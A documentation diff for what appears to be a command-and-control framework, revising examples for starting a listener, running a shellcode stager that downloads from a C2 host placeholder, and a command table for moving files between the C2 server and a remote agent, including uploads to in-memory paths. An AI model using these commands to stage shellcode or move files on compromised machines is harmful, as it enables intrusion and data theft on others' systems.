@@ -28,7 +28,7 @@ Examples:
 
 ```bash
 listener --action start --stager /tmp/agent --loader /tmp/loader.bin --port 8080 --key my_secret_key --type http
-shellcode_stager --DOWNLOAD_HOST 10.0.0.10 --DOWNLOAD_PORT 8080
+shellcode_stager --DOWNLOAD_HOST <c2-ip> --DOWNLOAD_PORT 8080 --DOWNLOAD_PATH / --DOWNLOAD_KEY my_secret_key --MODULE_PATH "" --DOWNLOADER_MODULE_PATH "" --LISTENER_TYPE HTTP
 ```
 
 Use `--help` on any module command to view its flags and descriptions.
@@ -48,7 +48,7 @@ These commands operate on the **selected agent's** file system.
 | `cp <src> <dst>`                   | Copy a file on the remote system.                |
 | `mv <src> <dst>`                   | Move/rename a file on the remote system.         |
 | `get --path <remote_path>`         | Download a file from the agent to the C2 server. |
-| `put --src <local> --dst <remote>` | Upload a file from the C2 server to the agent.   |
+| `put --src <local_file> --dst mem:///<remote_name>` | Upload a file from the C2 server to the agent.   |
 
 ## Network Commands
 
